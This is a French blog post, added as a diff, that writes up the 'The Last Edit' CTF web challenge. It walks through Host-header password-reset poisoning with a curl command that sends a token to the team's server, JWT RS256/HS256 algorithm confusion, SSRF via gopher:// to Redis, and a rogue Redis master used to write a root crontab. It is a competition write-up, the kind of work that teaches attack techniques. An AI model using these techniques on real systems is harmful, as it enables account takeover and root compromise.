@@ -1,0 +1,106 @@
+export const meta = {
+  title: "L'article qui refusait de mourir",
+  summary: "The Last Edit, 500 points aux qualifs du HackerLab 2026 : empêcher un journal de publier un article. On a mis trois jours et plus de 50 heures d'appel Discord à comprendre pourquoi il revenait toujours.",
+  date: "2026-12-02",
+  tags: ["ctf", "web", "redis", "hackerlab"],
+};
+
+On avait marqué l'article comme supprimé. La page d'accueil du *Tervalis Herald* affichait bien le dossier comme « spiked ». Puis l'heure de diffusion est arrivée, et le site a annoncé qu'un **service de continuité** avait restauré l'article. On a recommencé autrement, et le même message est revenu. Puis encore.
+
+C'était The Last Edit, un challenge web à 500 points des qualifications du HackerLab 2026. Il nous a bloqués, moi et mon équipe, pendant au moins trois jours, et on n'était pas les seuls. On a passé plus de 50 heures dans notre salon Discord à chercher.
+
+![Le salon Général de notre Discord, avec le compteur d'appel à 44 h 32](/img/last-edit-discord.png)
+
+## Ce qu'on demandait
+
+Le *Tervalis Herald* s'apprête à publier « le dossier Varga », une enquête sur l'ingénieur varélien Mateus Varga. Il faut l'empêcher de paraître. L'énoncé prévenait déjà que ce ne serait pas simple : le dossier « semble avoir développé une seconde vie, comme si quelqu'un, quelque part, refusait de laisser mourir cette version des faits ».
+
+![La une du Tervalis Herald : « Le dossier Varga », mise sous presse programmée, avec le compte à rebours](/img/last-edit-une.jpg)
+
+## Entrer dans la rédaction
+
+On connaissait l'adresse d'un journaliste, `sherlock4821@herald.trv`. Le site a un formulaire de mot de passe oublié, et le lien envoyé par mail est construit à partir de l'en-tête `Host` de la requête. Un robot, `HeraldMailAgent`, ouvre ensuite les liens reçus. Il suffisait d'envoyer la demande avec notre adresse comme `Host` :
+
+```bash
+curl -H "Host: <notre IP VPN>:8000" \
+  --data-urlencode "email=sherlock4821@herald.trv" \
+  http://<instance>:8080/newsroom/reset
+```
+
+Quelques secondes plus tard, notre petit serveur HTTP recevait le jeton de réinitialisation. On était connectés comme journaliste.
+
+## Devenir rédacteur en chef sans la clé
+
+La session est un JWT signé en RS256, et l'administration demande `role: editor`. Le serveur acceptait aussi des jetons HS256 en utilisant la clé publique RSA comme secret HMAC, une confusion d'algorithme classique. Le problème : aucune route ne donnait cette clé publique.
+
+On l'a reconstruite à partir de deux jetons. Pour une signature RSA, `s^e mod n = m`, donc `s^e - m` est un multiple de `n`. Avec deux signatures de la même clé, le PGCD des deux donne `n`, à un petit facteur près :
+
+```text
+pgcd(s1^e - m1, s2^e - m2) = k × n
+```
+
+Il fallait ensuite réécrire la clé au format PEM exact du serveur, octet par octet, puisque ces octets servent de secret HMAC. Avec un jeton HS256 `role: editor`, `/newsroom/admin` répondait 200.
+
+![L'espace rédaction en rédacteur en chef : le dossier Varga est « programmé » dans le conducteur de l'édition](/img/last-edit-redaction.jpg)
+
+## Parler à Redis par Gopher
+
+L'admin a un aperçu qui va chercher l'URL qu'on lui donne, et il accepte le schéma `gopher://`. ![La Bibliothèque de pièces de l'administration, dont le service d'aperçu va chercher ce qu'on lui demande](/img/last-edit-pieces.jpg)
+
+Gopher envoie des octets bruts sur un port TCP, ce qui permet de parler le protocole de Redis, qui écoutait en local :
+
+```text
+gopher://127.0.0.1:6379/_PING%0D%0AQUIT%0D%0A
+```
+
+Redis contenait deux clés, `herald:dossier:state` et `herald:deadline`.
+
+## Trois jours à voir l'article revenir
+
+C'est là qu'on a bloqué. On a essayé, entre autres :
+
+- remettre l'état à `spiked` plusieurs fois par seconde ;
+- écrire `spiked` directement dans Redis ;
+- repousser `herald:deadline`, puis la supprimer ;
+- retirer les droits d'écriture à l'utilisateur Redis par défaut, pour que plus rien ne puisse changer l'état.
+
+À chaque fois, la page avait l'air bonne, et à chaque fois l'article revenait.
+
+![« Retrait détecté. Le service de continuité rétablira l'édition à la diffusion. »](/img/last-edit-retrait.jpg)
+ On a aussi cherché des clés cachées (`continuity`, `armed`, `snapshot`), essayé de charger un module Redis (`MODULE LOAD` était désactivé) et même de faire tomber Redis. Rien.
+
+On a fini par comprendre en observant l'application de près, puis en lisant son code une fois root. Tout existait en double. L'état était dans Redis, mais aussi dans la mémoire de Flask, ce qui expliquait que la page affiche `spiked` même quand Redis refusait nos écritures. L'échéance aussi : celle de Redis servait au script de continuité, celle qui décidait du résultat était fixée en mémoire au démarrage. Et le « service de continuité » était une tâche cron, qui restaurait l'article depuis une sauvegarde au moment de la diffusion.
+
+Tout ce qu'on avait fait dans Redis ne touchait que ce que l'utilisateur voit. Il fallait désarmer le cron, sur la machine.
+
+![L'administration affichait le « Service de continuité éditoriale » comme armé, et le journal d'audit notait la protection anti-altération](/img/last-edit-admin.jpg)
+
+![Le journal d'audit de la rédaction](/img/last-edit-journal.jpg)
+
+## Écrire une crontab avec Redis
+
+Redis ne lance pas de commandes. Mais `CONFIG SET dir` change son répertoire de travail et échoue si le dossier n'existe pas, ce qui permet de sonder le disque. En le pointant sur `/proc/<pid>/cwd`, on a vu que Redis tournait en root, dans le même conteneur que `busybox-crond`.
+
+L'astuce classique, `CONFIG SET dbfilename` puis `SAVE`, écrit un dump Redis binaire, que cron refuse. On est passés par la réplication : un réplica Redis écrit sur le disque, tels quels, les octets que son maître lui envoie. On a donc lancé un faux maître qui répond à la poignée de main et envoie notre crontab comme « base de données » :
+
+```text
+CONFIG SET dir /var/spool/cron/crontabs
+CONFIG SET dbfilename root
+REPLICAOF <notre IP VPN> 6381
+```
+
+Avant ça, deux mauvaises cibles : `/etc/crontab`, que ce crond BusyBox ne lit pas, et une ligne avec un champ `root` en trop pour une crontab utilisateur.
+
+## Le dernier détail
+
+La crontab finale supprime la sauvegarde `/srv/backup/dossier-varga.json` et remplace la crontab root par une seule ligne inoffensive, `SHELL=/bin/sh`. Le serveur vérifiait que le fichier existe toujours et ne mentionne plus `continuity.sh` : le supprimer ne suffisait pas. Une première version écrivait un commentaire `# continuity disabled`, et le `#` cassait la ligne pour BusyBox.
+
+Dernier piège : notre fausse base n'étant pas un vrai dump, Redis pouvait vider ses clés pendant la resynchronisation. Il fallait remettre l'état à `spiked` en tout dernier. Cette fois, la page a affiché « Publication empêchée ».
+
+![La page d'accueil du Tervalis Herald : « Édition spéciale annulée, le dossier Varga ne paraîtra pas »](/img/last-edit-herald.png)
+
+## Après
+
+Ce flag nous a permis de garder notre avance au classement pendant un moment, puis d'autres équipes nous ont rattrapés. Je ne me souviens plus de tout ce qu'on a essayé pendant ces trois jours, et je regrette de ne pas avoir pris de notes au fil de l'eau. Ce qui m'a marqué, c'est qu'il fallait vraiment intercepter l'article avant sa publication, et tout ce que ça demandait pour y arriver.
+
+Le writeup complet, avec chaque commande, est sur [GitHub](https://github.com/4o4Dude/ctf-writeups/tree/main/hackerlab-2026/qualification/web/the-last-edit).
